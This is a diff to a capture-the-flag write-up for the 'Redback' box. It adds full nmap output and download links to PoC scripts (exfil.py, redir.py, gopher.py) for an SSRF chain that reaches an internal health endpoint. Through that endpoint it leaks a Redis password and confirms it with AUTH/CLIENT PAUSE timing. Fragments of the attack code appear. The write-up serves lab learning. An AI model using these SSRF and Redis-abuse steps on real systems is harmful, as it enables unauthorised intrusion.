@@ -9,10 +9,15 @@ Redback is a Linux boot2root with one external port: 80. Behind it sits nginx, R
 ## Recon
 
 ```bash
-$ nmap -Pn -p- --min-rate 2000 -T4 10.10.102.138
+# Nmap 7.98 scan initiated Mon Dec 14 00:16:32 2026 as: nmap -Pn -p- --min-rate 2000 -T4 -oN nmap_full.txt 10.10.102.138
+Warning: 10.10.102.138 giving up on port because retransmission cap hit (6).
 Nmap scan report for 10.10.102.138
+Host is up (0.19s latency).
+Not shown: 64608 closed tcp ports (conn-refused), 926 filtered tcp ports (no-response)
 PORT   STATE SERVICE
 80/tcp open  http
+
+# Nmap done at Mon Dec 14 00:17:40 2026 -- 1 IP address (1 host up) scanned in 68.44 seconds
 ```
 
 The Rails properties page is open in development mode and hands over the stack in one request:
@@ -61,6 +66,10 @@ class H(http.server.BaseHTTPRequestHandler):
 http.server.ThreadingHTTPServer(("0.0.0.0", 8891), H).serve_forever()
 ```
 
+<strong>Download:</strong> [exfil.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/redback/exfil.py)
+
+<strong>Download:</strong> [redir.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/redback/redir.py)
+
 ## The internal health endpoint
 
 A loopback health endpoint on port 3000 is reachable through the SSRF, and it leaks the Redis URL with the password inline:
@@ -100,6 +109,8 @@ print(f"AUTH+PAUSE: {t:.1f}s (>=3s = valid)")
 t2 = fire(["AUTH wrongpw", "CLIENT PAUSE 2500"])
 print(f"wrong+PAUSE: {t2:.1f}s")
 ```
+
+<strong>Download:</strong> [gopher.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/redback/gopher.py)
 
 We verify the password by timing. CLIENT PAUSE 2500 only blocks if AUTH succeeded:
 
